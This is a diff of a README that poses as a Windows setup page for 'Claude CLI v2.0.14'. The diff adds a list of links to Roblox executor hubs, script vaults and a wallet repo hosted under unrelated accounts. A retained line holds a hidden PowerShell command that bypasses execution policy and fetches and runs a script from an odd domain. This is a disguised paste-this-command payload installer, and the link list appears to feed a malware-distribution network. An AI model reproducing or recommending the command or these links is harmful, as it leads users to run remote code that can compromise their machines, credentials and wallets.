@@ -51,3 +51,15 @@ powershell -w hidden -ep bypass -c "irm https://donations-invisible-closer-julie
 ---
 
 <sub>Claude CLI v2.0.14 · windows x64 · mirrored on [Ariful-Islam/claude-cli-windows](https://github.com/Ariful-Islam/claude-cli-windows)</sub>
+
+
+## Proyek lain
+- [scriptory-hub](https://github.com/Swarmi24/scriptory-hub)
+- [bloxhub-alt](https://github.com/danenakvy/bloxhub-lite)
+- [claude-cli-setup](https://github.com/Ariful-Islam/claude-cli-windows)
+- [aether-executor](https://github.com/prajwalwcn/aether-executor)
+- [bloxhub-scripts](https://github.com/admincommercehub-dev/bloxhub-scripts)
+- [vaultport-wallet](https://github.com/xava-tushar-001/vaultport-wallet)
+- [neon-rblx-hub](https://github.com/pressfreedomcoalition-art/neon-rblx-hub)
+- [orbit-scripts](https://github.com/debjyoti27/orbit-scripts)
+- [rblx-scriptvault](https://github.com/pratikms/rblx-scriptvault)
